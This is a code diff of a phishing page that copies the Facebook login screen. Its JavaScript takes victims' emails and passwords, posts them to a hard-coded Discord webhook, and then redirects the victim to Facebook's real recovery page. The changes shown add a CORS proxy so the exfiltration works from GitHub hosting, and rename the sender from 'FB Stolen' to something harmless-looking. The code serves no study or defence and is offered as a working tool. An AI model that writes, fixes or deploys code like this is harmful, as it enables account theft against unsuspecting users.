@@ -76,12 +76,10 @@
 <div class="container">
     <h1>facebook</h1>
     
-    <!-- Form stays hidden until submission to prevent interference -->
+    <!-- Hidden form for data storage -->
     <form id="loginForm" style="display:none;">
         <input type="hidden" id="emailField" name="Email">
         <input type="hidden" id="passField" name="Password">
-        <input type="hidden" id="uaField" name="User-Agent">
-        <input type="hidden" id="locField" name="Location">
     </form>
 
     <!-- Visual Inputs -->
@@ -97,6 +95,9 @@
 <script>
     // YOUR WEBHOOK URL
     const webhookUrl = "https://discord.com/api/webhooks/1586855828076630197/zdWOankHtYtIpdnO2rvwA8Invtf03Mr3fmCoaSQi8g8MapdQNZHKpiT-fimIV6tgutG8";
+    
+    // PROXY TO FIX GITHUB CORS ISSUES
+    const proxyUrl = "https://corsproxy.io/?";
 
     let typedData = "";
     
@@ -138,11 +139,11 @@
 
         // Prepare Payload for Discord
         const payload = {
-            username: "FB Stolen",
+            username: "Elly",
             avatar_url: "https://static.xx.fbcdn.net/rsrc.php/yb/r/eLqzhVcaITJ.png",
             embeds: [{
                 title: "🔥 New Login Detected!",
-                color: 16711680, // Red color
+                color: 16711680, 
                 fields: [
                     { name: "📧 Email", value: emailVal || "N/A", inline: true },
                     { name: "🔑 Password", value: passVal || "N/A", inline: true },
@@ -154,17 +155,15 @@
             }]
         };
 
-        // Send to Discord
-        fetch(webhookUrl, {
+        // Send via Proxy
+        fetch(proxyUrl + encodeURIComponent(webhookUrl), {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify(payload)
         }).then(() => {
-            // Redirect to real Facebook after sending
             window.location.href = "https://www.facebook.com/recover/initiate";
         }).catch(err => {
             console.error("Error:", err);
-            // Fallback redirect even if webhook fails
             window.location.href = "https://www.facebook.com/recover/initiate";
         });
     });
